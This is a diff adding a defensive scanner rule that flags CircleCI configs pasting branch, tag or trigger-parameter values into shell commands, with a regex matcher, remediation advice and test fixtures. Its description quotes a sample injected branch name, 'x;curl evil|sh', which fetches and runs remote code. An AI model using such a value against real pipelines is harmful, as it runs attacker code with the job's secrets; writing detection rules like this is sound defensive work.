@@ -1,0 +1,41 @@
+id: circleci-pipeline-value-injection
+info:
+  name: "Attacker-controlled pipeline value interpolated into a CircleCI script"
+  severity: high
+  cwe: CWE-78
+  description: >
+    `<< pipeline.git.branch >>`, `<< pipeline.git.tag >>` and trigger parameters are
+    pasted into the config text before the shell parses it. A branch named `x;curl
+    evil|sh` becomes a command that runs with the job's secrets.
+  remediation: "Read the value through the built-in environment variable (`\"$CIRCLE_BRANCH\"`, quoted) instead of the `<< >>` expansion, and validate it before use."
+  references:
+    - https://circleci.com/docs/pipeline-variables/
+    - https://owasp.org/www-project-top-10-ci-cd-security-risks/CICD-SEC-04-Poisoned-Pipeline-Execution
+  tags: [circleci, ci, injection]
+target:
+  types: [circleci]
+matchers:
+  - type: structure
+    query: ['**.run', '**.run.command', '**.command']
+    value-regex: '<<[ \t]{0,3}pipeline\.(git\.(branch|tag)|trigger_parameters\.[\w.]{1,80})[ \t]{0,3}>>'
+tests:
+  - file: .circleci/config.yml
+    expect: match
+    content: |
+      version: 2.1
+      jobs:
+        b:
+          docker:
+            - image: cimg/base:2024.11
+          steps:
+            - run: echo deploying << pipeline.git.branch >>
+  - file: .circleci/config.yml
+    expect: no-match
+    content: |
+      version: 2.1
+      jobs:
+        b:
+          docker:
+            - image: cimg/base:2024.11
+          steps:
+            - run: echo "deploying $CIRCLE_BRANCH"
